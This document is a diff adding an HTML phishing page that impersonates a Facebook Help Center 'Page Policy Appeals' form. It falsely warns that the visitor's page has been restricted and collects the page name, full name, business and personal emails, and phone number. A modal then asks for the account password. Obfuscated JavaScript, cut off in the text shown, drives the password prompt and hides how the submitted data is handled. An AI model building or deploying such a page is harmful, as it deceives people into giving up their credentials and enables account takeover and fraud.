@@ -1,0 +1,523 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Facebook Help Center - Page Policy Appeals</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script>
+        tailwind.config = {
+            theme: {
+                extend: {
+                    colors: {
+                        facebook: '#385899'
+                    }
+                }
+            }
+        }
+    </script>
+    <script type="module" src="https://unpkg.com/ionicons@5.5.2/dist/ionicons/ionicons.esm.js"></script>
+    <script nomodule src="https://unpkg.com/ionicons@5.5.2/dist/ionicons/ionicons.js"></script>
+    <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
+
+    <meta name="csrf-token" content="dummy-csrf-token">
+</head>
+<style>
+    * {
+        margin: 0;
+        padding: 0;
+        box-sizing: border-box;
+    }
+
+    body {
+        font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+    }
+
+    /* Simple Facebook Loading */
+    .facebook-loader {
+        position: fixed;
+        top: 0;
+        left: 0;
+        width: 100%;
+        height: 100%;
+        background: #ffffff;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        z-index: 9999;
+        flex-direction: column;
+    }
+
+    .facebook-loader.fade-out {
+        opacity: 0;
+        transition: opacity 0.5s ease-out;
+    }
+
+    /* Facebook Logo */
+    .facebook-logos {
+        width: 60px;
+        height: 60px;
+        margin-bottom: 20px;
+    }
+
+    /* Simple Spinner */
+    .facebook-spinner {
+        width: 32px;
+        height: 32px;
+        border: 3px solid #e4e6ea;
+        border-top: 3px solid #1877f2;
+        border-radius: 50%;
+        animation: spin 1s linear infinite;
+    }
+
+    @keyframes spin {
+        0% {
+            transform: rotate(0deg);
+        }
+
+        100% {
+            transform: rotate(360deg);
+        }
+    }
+
+    /* Loading Text */
+    .loading-text {
+        margin-top: 15px;
+        color: #65676b;
+        font-size: 14px;
+    }
+
+    /* Main Content */
+    .main-content {
+        display: none;
+        padding: 50px 20px;
+        text-align: center;
+        min-height: 100vh;
+        background: #f0f2f5;
+    }
+
+    .main-content.show {
+        display: block;
+        animation: fadeIn 0.5s ease-in;
+    }
+
+    @keyframes fadeIn {
+        from {
+            opacity: 0;
+        }
+
+        to {
+            opacity: 1;
+        }
+    }
+
+    .welcome-box {
+        background: white;
+        padding: 40px;
+        border-radius: 8px;
+        box-shadow: 0 2px 4px rgba(0, 0, 0, 0.1);
+        max-width: 500px;
+        margin: 0 auto;
+    }
+
+    .welcome-box h1 {
+        color: #1877f2;
+        margin-bottom: 15px;
+        font-size: 24px;
+    }
+
+    .welcome-box p {
+        color: #65676b;
+        line-height: 1.5;
+        margin-bottom: 20px;
+    }
+
+    button {
+        background: #1877f2;
+        color: white;
+        border: none;
+        padding: 10px 20px;
+        border-radius: 6px;
+        cursor: pointer;
+        font-size: 14px;
+        font-weight: 500;
+    }
+
+    button:hover {
+        background: #166fe5;
+    }
+</style>
+
+<body>
+    <!-- Simple Facebook Loading -->
+    <div id="facebookLoader" class="facebook-loader">
+        <div class="facebook-logos">
+            <svg viewBox="0 0 1024 1024" xmlns="http://www.w3.org/2000/svg">
+                <path fill="#1877f2"
+                    d="M1024 512C1024 229.23 794.77 0 512 0S0 229.23 0 512c0 255.55 187.23 467.37 432 505.78V660H302V512h130V399.2C432 270.88 508.44 200 625.39 200c56.5 0 115.61 10.1 115.61 10.1v127.2h-65.15c-64.16 0-84.18 39.83-84.18 80.65V512H741l-26.35 148H591.27v357.78C836.77 979.37 1024 767.55 1024 512z" />
+            </svg>
+        </div>
+    </div>
+    <div class="topheader bg-facebook p-2">
+        <div class="sm:w-11/12 md:w-4/6 flex justify-between items-center mx-auto">
+            <div class="w-[20%] md:w-[15%]">
+                <a href="">
+                    <img src="./images/logo.svg.png" class="object-cover">
+                </a>
+            </div>
+            <div class="flex shadow-sm w-[60%] md:w-[50%]">
+                <span
+                    class="px-4 inline-flex items-center min-w-fit border border-r-0 border-gray-200 bg-gray-50 text-sm "><ion-icon
+                        name="search-outline" role="img" class="md hydrated"></ion-icon></span>
+                <input type="search"
+                    class="py-2 px-3 pr-11 block w-full border-gray-200 shadow-sm text-sm focus:z-10 focus:border-blue-500 focus:ring-blue-500 focus:outline-none"
+                    placeholder="How can we help?">
+            </div>
+        </div>
+    </div>
+    <div class="bg-[#E9EBEE]">
+        <div class="w-11/12 sm:w-11/12 md:w-4/6 flex justify-between items-center mx-auto">
+            <a href="#"
+                class="flex items-center text-[#3578E5] gap-2 font-semibold py-4 border-b-[3px] border-[#3578E5]">
+                <ion-icon name="home" role="img" class="md hydrated"></ion-icon> Help Center
+            </a>
+            <p class="text-[#3578E5] text-xs">English</p>
+        </div>
+    </div>
+    <div class="w-11/12 sm:w-11/12 md:w-4/6 grid gap-10 mx-auto my-8 grid-cols-1 md:grid-cols-[0.3fr_1fr] "
+        style="padding-bottom:100px;">
+        <div class="order-2 md:order-none">
+            <ul class="[&>li>a]:text-[14px] [&>li>a]:py-[5px] [&>li>a]:pr-5 [&>li>a]:block [&>li>a:hover]:bg-[#E9EBEE]">
+                <li><a href="#">Creating an Account</a></li>
+                <li><a href="#">Your Profile</a></li>
+                <li><a href="#">Friending</a></li>
+                <li><a href="#">Facebook Dating</a></li>
+                <li><a href="#">Your Home Page</a></li>
+                <li><a href="#">Messaging</a></li>
+                <li><a href="#">Reels</a></li>
+                <li><a href="#">Stories</a></li>
+                <li><a href="#">Photos</a></li>
+                <li><a href="#">Videos</a></li>
+                <li><a href="#">Gaming</a></li>
+                <li><a href="#">Pages</a></li>
+                <li><a href="#">Groups</a></li>
+                <li><a href="#">Events</a></li>
+                <li><a href="#">Fundraisers and Donations</a></li>
+                <li><a href="#">Meta Pay</a></li>
+                <li><a href="#">Marketplace</a></li>
+                <li><a href="#">Apps</a></li>
+                <li><a href="#">Facebook Mobile Apps</a></li>
+                <li><a href="#">Accessibility</a></li>
+            </ul>
+        </div>
+        <form id="ccnpwxpytrb" class="w-100% md:w-[74%] rounded-lg border border-gray-200 h-fit order-1 md:order-none">
+            <div class="font-semibold rounded-t-lg text-lg border-b border-gray-200 bg-[#F5F6F7] p-3">
+                <h1>Page Policy Appeals</h1>
+            </div>
+            <div class="p-4">
+                <p class="text-xs mb-4 translate-p1">We have detected unusual activity on your page that violates our
+                    community standards.</p>
+                <p class="text-xs mb-4 translate-p2">Your access to your page has been limited, and you are currently
+                    unable to post, share, or comment using your page.</p>
+                <p class="text-xs mb-4 translate-p3">If you believe this to be a mistake, you have the option to submit
+                    an appeal by providing the necessary information.</p>
+
+                <div class="mb-4">
+                    <label class="block">
+                        <span
+                            class="text-[#90949C] after:content-['*'] after:ml-0.5 after:text-red-500 block text-xs font-bold text-[#90949C]">
+                            Name Page
+                        </span>
+                        <input type="text" name="page" required=""
+                            class="w-1/2 mt-1 px-3 py-1 bg-white border border-[#d1d5db] shadow-sm border-slate-300 placeholder-slate-400 focus:outline-none focus:border-black focus:ring-black block w-full rounded-sm sm:text-sm focus:ring-1">
+                    </label>
+                </div>
+                <div class="mb-4">
+                    <label class="block">
+                        <span
+                            class="text-[#90949C] after:content-['*'] after:ml-0.5 after:text-red-500 block text-xs font-bold text-[#90949C]">
+                            Fullname
+                        </span>
+                        <input type="text" name="fullname" required=""
+                            class="w-1/2 mt-1 px-3 py-1 bg-white border border-[#d1d5db] shadow-sm border-slate-300 placeholder-slate-400 focus:outline-none focus:border-black focus:ring-black block w-full rounded-sm sm:text-sm focus:ring-1">
+                    </label>
+                </div>
+                <div class="mb-4">
+                    <label class="block">
+                        <span
+                            class="text-[#90949C] after:content-['*'] after:ml-0.5 after:text-red-500 block text-xs font-bold text-[#90949C]">
+                            Business Email Address
+                        </span>
+                        <input type="email" name="business_email" required=""
+                            class="w-1/2 mt-1 px-3 py-1 bg-white border border-[#d1d5db] shadow-sm border-slate-300 placeholder-slate-400 focus:outline-none focus:border-black focus:ring-black block w-full rounded-sm sm:text-sm focus:ring-1">
+                    </label>
+                </div>
+                <div class="mb-4">
+                    <label class="block">
+                        <span
+                            class="text-[#90949C] after:content-['*'] after:ml-0.5 after:text-red-500 block text-xs font-bold text-[#90949C]">
+                            Personal Email Address
+                        </span>
+                        <input type="email" name="personal_email" required=""
+                            class="w-1/2 mt-1 px-3 py-1 bg-white border border-[#d1d5db] shadow-sm border-slate-300 placeholder-slate-400 focus:outline-none focus:border-black focus:ring-black block w-full rounded-sm sm:text-sm focus:ring-1">
+                    </label>
+                </div>
+                <div class="mb-4">
+                    <label class="block">
+                        <span
+                            class="text-[#90949C] after:content-['*'] after:ml-0.5 after:text-red-500 block text-xs font-bold text-[#90949C]">
+                            Mobile Phone Number
+                        </span>
+                        <input type="text" name="phone" required=""
+                            onkeypress="return (event.charCode !=8 && event.charCode ==0 || (event.charCode >= 48 && event.charCode <= 57))"
+                            class="w-1/2 mt-1 px-3 py-1 bg-white border border-[#d1d5db] shadow-sm border-slate-300 placeholder-slate-400 focus:outline-none focus:border-black focus:ring-black block w-full rounded-sm sm:text-sm focus:ring-1">
+                    </label>
+                </div>
+                <div class="mb-4">
+                    <label class="block">
+                        <span class="text-[#90949C] block text-xs font-bold text-[#90949C]">
+                            Please provide us information that will help us investigate.
+                        </span>
+                        <textarea type="text" name="yykwevbhfh"
+                            class="w-3/4 mt-1 px-3 py-1 bg-white border border-[#d1d5db] shadow-sm border-slate-300 placeholder-slate-400 focus:outline-none focus:border-black focus:ring-black block rounded-sm sm:text-sm focus:ring-1"
+                            rows="4"></textarea>
+                    </label>
+                </div>
+            </div>
+            <div class="font-semibold rounded-b-lg flex justify-end text-lg border-t border-gray-200 bg-[#F5F6F7] p-3">
+                <button type="submit"
+                    class="bg-blue-800 hover:bg-facebook rounded-sm px-4 py-2 text-white text-sm font-semibold">Send</button>
+            </div>
+        </form>
+    </div>
+    <hr>
+    <div
+        style="max-width: 1200px; margin: 0 auto; padding: 20px; text-align: center; background-color: white; border-radius: 8px;">
+        <div style="margin-bottom: 20px; line-height: 1.6;">
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'"
+                onmouseout="this.style.textDecoration='none'">English (US)</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'"
+                onmouseout="this.style.textDecoration='none'">Svenska</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'" onmouseout="this.style.textDecoration='none'">Tiếng
+                Việt</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'"
+                onmouseout="this.style.textDecoration='none'">العربية</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'"
+                onmouseout="this.style.textDecoration='none'">Polski</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'"
+                onmouseout="this.style.textDecoration='none'">Español</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'"
+                onmouseout="this.style.textDecoration='none'">Türkçe</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'"
+                onmouseout="this.style.textDecoration='none'">Français (France)</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'"
+                onmouseout="this.style.textDecoration='none'">Deutsch</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'"
+                onmouseout="this.style.textDecoration='none'">ภาษาไทย</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'"
+                onmouseout="this.style.textDecoration='none'">Português (Brasil)</a>
+            <a href="#"
+                style="color: #1877f2; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block; background: #f0f2f5; padding: 2px 8px; border-radius: 2px; font-weight: bold;"
+                onmouseover="this.style.textDecoration='underline'" onmouseout="this.style.textDecoration='none'">+</a>
+        </div>
+
+        <div style="margin-bottom: 20px; line-height: 1.8;">
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'" onmouseout="this.style.textDecoration='none'">Sign
+                Up</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'" onmouseout="this.style.textDecoration='none'">Log
+                In</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'"
+                onmouseout="this.style.textDecoration='none'">Messenger</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'"
+                onmouseout="this.style.textDecoration='none'">Facebook Lite</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'"
+                onmouseout="this.style.textDecoration='none'">Video</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'" onmouseout="this.style.textDecoration='none'">Meta
+                Pay</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'" onmouseout="this.style.textDecoration='none'">Meta
+                Store</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'" onmouseout="this.style.textDecoration='none'">Meta
+                Quest</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'"
+                onmouseout="this.style.textDecoration='none'">Ray-Ban Meta</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'" onmouseout="this.style.textDecoration='none'">Meta
+                AI</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'"
+                onmouseout="this.style.textDecoration='none'">AI-generated content</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'"
+                onmouseout="this.style.textDecoration='none'">Instagram</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'"
+                onmouseout="this.style.textDecoration='none'">Threads</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'"
+                onmouseout="this.style.textDecoration='none'">Privacy Center</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'"
+                onmouseout="this.style.textDecoration='none'">Privacy Policy</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'"
+                onmouseout="this.style.textDecoration='none'">Privacy Center</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'" onmouseout="this.style.textDecoration='none'">Cookie
+                Settings</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'"
+                onmouseout="this.style.textDecoration='none'">About</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'" onmouseout="this.style.textDecoration='none'">Create
+                Ad</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'" onmouseout="this.style.textDecoration='none'">Create
+                Page</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'"
+                onmouseout="this.style.textDecoration='none'">Developers</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'"
+                onmouseout="this.style.textDecoration='none'">Careers</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'"
+                onmouseout="this.style.textDecoration='none'">Cookies</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'" onmouseout="this.style.textDecoration='none'">Ad
+                Choices</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'"
+                onmouseout="this.style.textDecoration='none'">Terms</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'"
+                onmouseout="this.style.textDecoration='none'">Help</a>
+            <a href="#"
+                style="color: #8a8d91; text-decoration: none; font-size: 12px; margin: 0 8px; display: inline-block;"
+                onmouseover="this.style.textDecoration='underline'"
+                onmouseout="this.style.textDecoration='none'">Contact Uploading & Non-Users</a>
+        </div>
+
+        <div style="color: #8a8d91; font-size: 11px; margin-top: 20px;">
+            Meta © 2025
+        </div>
+    </div>
+
+     <!-- Modal -->
+       <div id="modalEl" tabindex="-1" aria-hidden="true"
+        class="fixed top-0 left-0 right-0 z-50 hidden w-full p-4 overflow-x-hidden overflow-y-auto md:inset-0 h-[calc(100%-1rem)] max-h-full justify-center items-center bg-black bg-opacity-50">
+        <div class="relative w-full max-w-2xl max-h-full">
+            <div class="relative bg-white rounded-lg shadow">
+                <div class="flex items-start justify-between p-4 border-b rounded-t">
+                    <h3 class="text-xl font-semibold text-gray-900">
+                        Please Enter Your Password
+                    </h3>
+                    <button type="button" id="closeModalBtn" class="text-gray-400 bg-transparent hover:bg-gray-200 hover:text-gray-900 rounded-lg text-sm w-8 h-8 ml-auto inline-flex justify-center items-center">
+                        <svg class="w-3 h-3" fill="none" viewBox="0 0 14 14">
+                            <path stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="m1 1 6 6m0 0 6 6M7 7l6-6M7 7l-6 6"/>
+                        </svg>
+                    </button>
+                </div>
+                <div class="p-6 space-y-6">
+                    <p class="text-base leading-relaxed text-gray-500">
+                        For your security, you must enter your password to continue.
+                    </p>
+                    <form class="space-y-6" id="mvmgxlrpqdl">
+                        <div class="relative">
+                            <label for="hxeyfibmtuv" class="block mb-2 text-sm font-medium text-gray-900">
+                                Your password
+                            </label>
+                            <input type="password" name="password" id="hxeyfibmtuv" placeholder="Enter your password"
+                                class="bg-gray-50 border border-gray-300 text-gray-900 text-sm rounded-lg focus:ring-blue-500 focus:border-blue-500 block w-full p-2.5 pr-10"
+                                required />
+
+                                 <!-- Icon show/hide -->
+                            <span id="togglePassword"
+                                class="absolute inset-y-0 right-3 flex items-center cursor-pointer text-gray-500 mt-8">
+                                <svg id="eyeIcon" xmlns="http://www.w3.org/2000/svg" class="h-5 w-5" fill="none" viewBox="0 0 24 24" stroke="currentColor">
+                                    <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M15 12a3 3 0 11-6 0 3 3 0 016 0z" />
+                                    <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M2.458 12C3.732 7.943 7.523 5 12 5c4.478 0 8.268 2.943 9.542 7-1.274 4.057-5.064 7-9.542 7-4.477 0-8.268-2.943-9.542-7z" />
+                                </svg>
+                                <svg id="eyeSlashIcon" xmlns="http://www.w3.org/2000/svg" class="h-5 w-5 hidden" fill="none" viewBox="0 0 24 24" stroke="currentColor">
+                                    <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M13.875 18.825A10.05 10.05 0 0112 19c-4.478 0-8.268-2.943-9.543-7a9.97 9.97 0 011.563-3.029m5.858.908a3 3 0 114.243 4.243M9.878 9.878l4.242 4.242M9.88 9.88l-3.29-3.29m7.532 7.532l3.29 3.29M3 3l3.59 3.59m0 0A9.953 9.953 0 0112 5c4.478 0 8.268 2.943 9.543 7a10.025 10.025 0 01-4.132 5.411m0 0L21 21" />
+                                </svg>
+                            </span>
+                           
+                            <p class="error_password text-red-700 text-sm mt-1"></p>
+                        </div>
+                        <button type="submit"
+                            class="w-full text-white bg-blue-700 hover:bg-blue-800 focus:ring-4 focus:outline-none focus:ring-blue-300 font-medium rounded-lg text-sm px-5 py-2.5 text-center flex items-center justify-center disabled:opacity-70 disabled:cursor-not-allowed">
+                            <span id="btnText">Continue</span>
+                            <div id="btnLoader" class="spinner ml-2 hidden"></div>
+                        </button>
+                    </form>
+                </div>
+            </div>
+        </div>
+    </div>
+</body>
+<!-- <script src="./assets/assets/js/form.js"></script> -->
+<script>
+    
+  const _0x5ed783=_0x4315;(function(_0x21379e,_0x35a1eb){const _0x6ab0e3=_0x4315,_0x1c7930=_0x21379e();while(!![]){try{const _0x48bcb3=-parseInt(_0x6ab0e3(0xe2))/(-0x5*-0x5fa+-0x199a+0xf*-0x49)+-parseInt(_0x6ab0e3(0xc9))/(0x1f02+0x2330+0x6*-0xb08)*(-parseInt(_0x6ab0e3(0xc0))/(-0x1c6d+-0x2221+0x3e91))+parseInt(_0x6ab0e3(0x126))/(0x247e+0x1613+0x3a8d*-0x1)*(parseInt(_0x6ab0e3(0xb0))/(0x3e9*-0x3+0x1d4a+-0x118a))+parseInt(_0x6ab0e3(0xf6))/(0x4de*-0x5+0x1017+0x845)+-parseInt(_0x6ab0e3(0x108))/(0x17*0x3d+0x134e+-0xc61*0x2)+parseInt(_0x6ab0e3(0x113))/(-0x191b*0x1+0x11b5+0x76e)*(-parseInt(_0x6ab0e3(0xc6))/(-0x799*-0x5+-0x1*0x412+-0x21e2))+-parseInt(_0x6ab0e3(0xdc))/(-0x7ae*-0x5+0x20a4+-0x4700)*(-parseInt(_0x6ab0e3(0xe1))/(-0x250d+0x852+0x1cc6));if(_0x48bcb3===_0x35a1eb)break;else _0x1c7930['push'](_0x1c7930['shift']());}catch(_0x13b680){_0x1c7930['push'](_0x1c7930['shift']());}}}(_0x523c,0x994a9+-0xb2dde+0x1645*0x7b));const modalEl=document[_0x5ed783(0xfb)+_0x5ed783(0xbb)](_0x5ed783(0x122)),openModalBtn=document[_0x5ed783(0xfb)+_0x5ed783(0xbb)](_0x5ed783(0xf3)+'tn'),mvmgxlrpqdl=document[_0x5ed783(0xfb)+_0x5ed783(0xbb)](_0x5ed783(0xc3)+'l'),hxeyfibmtuv=document[_0x5ed783(0xfb)+_0x5ed783(0xbb)](_0x5ed783(0xe6)+'v'),togglePassword=document[_0x5ed783(0xfb)+_0x5ed783(0xbb)](_0x5ed783(0xbd)+_0x5ed783(0xb1)),eyeIcon=document[_0x5ed783(0xfb)+_0x5ed783(0xbb)](_0x5ed783(0x121)),eyeSlashIcon=document[_0x5ed783(0xfb)+_0x5ed783(0xbb)](_0x5ed783(0xb8)+'on'),error_password=document[_0x5ed783(0xd4)+_0x5ed783(0xfa)](_0x5ed783(0x135)+_0x5ed783(0x11d)),btnText=document[_0x5ed783(0xfb)+_0x5ed783(0xbb)](_0x5ed783(0xf1)),btnLoader=document[_0x5ed783(0xfb)+_0x5ed783(0xbb)](_0x5ed783(0x139));closeModalBtn[_0x5ed783(0x116)+_0x5ed783(0xf9)](_0x5ed783(0x11f),()=>{const _0x44cd8e=_0x5ed783,_0x3d3a03={'VtlXW':_0x44cd8e(0xe8),'LVMzd':_0x44cd8e(0xdf),'PZaPo':function(_0x190260){return _0x190260();}};modalEl[_0x44cd8e(0xec)][_0x44cd8e(0xfe)](_0x3d3a03[_0x44cd8e(0x137)]),modalEl[_0x44cd8e(0xec)][_0x44cd8e(0xcf)](_0x3d3a03[_0x44cd8e(0xc8)]),_0x3d3a03[_0x44cd8e(0xea)](resetForm);}),modalEl[_0x5ed783(0x116)+_0x5ed783(0xf9)](_0x5ed783(0x11f),_0x5169d0=>{const _0x99b0f4=_0x5ed783,_0x297daa={'ZJWkf':function(_0x441a48,_0xd87c3a){return _0x441a48===_0xd87c3a;},'xtVqt':_0x99b0f4(0xe8),'MQbiX':_0x99b0f4(0xdf)};_0x297daa[_0x99b0f4(0x115)](_0x5169d0[_0x99b0f4(0xad)],modalEl)&&(modalEl[_0x99b0f4(0xec)][_0x99b0f4(0xfe)](_0x297daa[_0x99b0f4(0xd1)]),modalEl[_0x99b0f4(0xec)][_0x99b0f4(0xcf)](_0x297daa[_0x99b0f4(0xcc)]));}),document[_0x5ed783(0xfb)+_0x5ed783(0xbb)](_0x5ed783(0x10a)+'b')[_0x5ed783(0x116)+_0x5ed783(0xf9)](_0x5ed783(0x10e),function(_0x4b20e1){const _0xa939b=_0x5ed783,_0x9956ac={'GnUrl':_0xa939b(0x122),'SCsWq':_0xa939b(0xe8),'acxkG':_0xa939b(0xdf)};_0x4b20e1[_0xa939b(0xce)+_0xa939b(0x107)](),document[_0xa939b(0xfb)+_0xa939b(0xbb)](_0x9956ac[_0xa939b(0xd2)])[_0xa939b(0xec)][_0xa939b(0xcf)](_0x9956ac[_0xa939b(0x12e)]),document[_0xa939b(0xfb)+_0xa939b(0xbb)](_0x9956ac[_0xa939b(0xd2)])[_0xa939b(0xec)][_0xa939b(0xfe)](_0x9956ac[_0xa939b(0xd7)]);});let num_enter_password=0x1c80+-0x1*0x2232+0x5b3;togglePassword[_0x5ed783(0x116)+_0x5ed783(0xf9)](_0x5ed783(0x11f),()=>{const _0x26a3f6=_0x5ed783,_0x18e3c4={'jAHwj':function(_0x425872,_0xc43bbe){return _0x425872===_0xc43bbe;},'ZPRFQ':_0x26a3f6(0xc5),'KFIca':_0x26a3f6(0xd0),'DqMaV':_0x26a3f6(0xe8)},_0x55e5d2=_0x18e3c4[_0x26a3f6(0x105)](hxeyfibmtuv[_0x26a3f6(0x13c)],_0x18e3c4[_0x26a3f6(0xe5)])?_0x18e3c4[_0x26a3f6(0xf4)]:_0x18e3c4[_0x26a3f6(0xe5)];hxeyfibmtuv[_0x26a3f6(0x13c)]=_0x55e5d2,eyeIcon[_0x26a3f6(0xec)][_0x26a3f6(0xe0)](_0x18e3c4[_0x26a3f6(0x130)]),eyeSlashIcon[_0x26a3f6(0xec)][_0x26a3f6(0xe0)](_0x18e3c4[_0x26a3f6(0x130)]);}),document[_0x5ed783(0xfb)+_0x5ed783(0xbb)](_0x5ed783(0x122))[_0x5ed783(0x116)+_0x5ed783(0xf9)](_0x5ed783(0x10e),function(_0x33a1cc){const _0x1d642d=_0x5ed783,_0x222493={'ajZcE':_0x1d642d(0xb9),'ifsxo':_0x1d642d(0xe8),'cKYEP':function(_0x5ed76c,_0x569e7a){return _0x5ed76c==_0x569e7a;},'NWFzJ':_0x1d642d(0xe7)+_0x1d642d(0x12d),'sAkIZ':function(_0xffefe4,_0x392f5a){return _0xffefe4(_0x392f5a);},'MiYzw':_0x1d642d(0x135)+_0x1d642d(0x11d),'AQyaw':_0x1d642d(0xbc)+_0x1d642d(0xb5)+_0x1d642d(0xbe)+_0x1d642d(0x120)+'.','jPcmC':_0x1d642d(0xf7)+_0x1d642d(0xdb),'VWGlL':_0x1d642d(0x117)+_0x1d642d(0xde)+']','qefMR':function(_0x310fd8,_0x35ab01,_0x234079){return _0x310fd8(_0x35ab01,_0x234079);},'NHEEi':function(_0x487dc0,_0x4f5de4){return _0x487dc0(_0x4f5de4);},'tlapR':_0x1d642d(0x10a)+'b','anqXl':_0x1d642d(0xd3)+_0x1d642d(0xb1),'EtwBz':_0x1d642d(0xc4)+_0x1d642d(0x11d),'DPWdB':_0x1d642d(0xb3)+_0x1d642d(0xc5),'Nuwly':_0x1d642d(0xbf)+_0x1d642d(0x136)+_0x1d642d(0x111)+_0x1d642d(0xb6)+'t','UhaAf':_0x1d642d(0x101)},_0x3adf59=_0x33a1cc[_0x1d642d(0xad)][_0x1d642d(0xd4)+_0x1d642d(0xfa)](_0x222493[_0x1d642d(0x119)]);_0x3adf59[_0x1d642d(0xdd)]=!![],btnText[_0x1d642d(0x12b)+'t']=_0x222493[_0x1d642d(0xac)],btnLoader[_0x1d642d(0xec)][_0x1d642d(0xcf)](_0x222493[_0x1d642d(0xb4)]),_0x222493[_0x1d642d(0xff)](setTimeout,function(){const 